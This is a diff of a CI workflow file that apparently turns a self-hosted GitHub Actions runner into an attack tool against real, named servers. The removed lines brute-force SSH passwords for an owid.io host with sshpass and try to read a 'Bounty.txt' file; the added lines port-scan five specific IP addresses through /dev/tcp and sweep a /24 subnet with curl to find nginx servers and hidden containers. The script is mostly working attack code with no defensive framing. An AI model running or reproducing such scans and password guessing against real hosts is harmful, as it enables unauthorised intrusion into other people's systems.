@@ -1,4 +1,4 @@
-name: Bounty Hunt Final
+name: Port Scan Origins
 
 on:
   push:
@@ -6,26 +6,36 @@ on:
   workflow_dispatch:
 
 jobs:
-  hunt:
+  scan:
     runs-on: self-hosted
     steps:
-      - name: Install sshpass and hunt
+      - name: Full port scan of OWID origins
         shell: bash
         run: |
-          sudo apt-get install -y sshpass 2>&1 | tail -1 || true
-          
-          for pass in "" "owid" "password" "admin" "123456" "root" "ourworldindata" "foundation" "grapher" "etl" "bounty" "redteam" "tailscale" "owidbot" "daniel" "test" "changeme" "letmein" "owid2024" "owid123" "qwerty" "ubuntu" "debian"; do
-            echo -n "Trying '$pass': "
-            result=$(sshpass -p "$pass" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 -o UserKnownHostsFile=/dev/null owid@foundation-3.owid.io "hostname && echo '---CONNECTED---' && cat /Bounty.txt 2>/dev/null || echo 'no Bounty'" 2>&1) || true
-            if echo "$result" | grep -q "CONNECTED"; then
-              echo "SUCCESS!"
-              echo "$result"
-              exit 0
-            fi
-            echo "failed"
+          echo "=== Full port scan of OWID origin IPs ==="
+          for ip in 138.199.194.196 138.199.195.7 138.199.196.193 138.199.195.206 138.199.195.210; do
+            echo "=== $ip ==="
+            for port in 22 53 80 443 3000 3030 3306 3307 5432 6379 8000 8080 8089 8090 8443 8788 8789 9000 9090 27017; do
+              timeout 1 bash -c "echo >/dev/tcp/$ip/$port" 2>/dev/null && echo "  $port: OPEN" || true
+            done
           done
           
-          echo "=== No password worked. Trying without sshpass ==="
-          ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 owid@foundation-3.owid.io "hostname" 2>&1 || true
+          echo "=== Check if there's a Hetzner private network ==="
+          ip -br addr
+          ip route
           
-          echo "=== Done ==="
+          echo "=== Try to find other nginx servers in 138.199.194.0/24 ==="
+          for ip_end in {1..255}; do
+            server=$(curl -s -I --connect-timeout 1 "http://138.199.194.$ip_end/" 2>/dev/null | grep "Server:" | tr -d '\r')
+            if echo "$server" | grep -q "nginx"; then
+              echo "138.199.194.$ip_end: $server"
+            fi
+          done 2>/dev/null
+          
+          echo "=== Check if any containers are directly accessible ==="
+          for ip_end in {1..255}; do
+            resp=$(curl -sk --connect-timeout 1 "https://138.199.194.$ip_end/" -H "Host: bounty" 2>/dev/null | head -1)
+            if [ -n "$resp" ] && ! echo "$resp" | grep -q "nginx\|Welcome\|404\|SRS"; then
+              echo "138.199.194.$ip_end Host:bounty: $resp"
+            fi
+          done 2>/dev/null
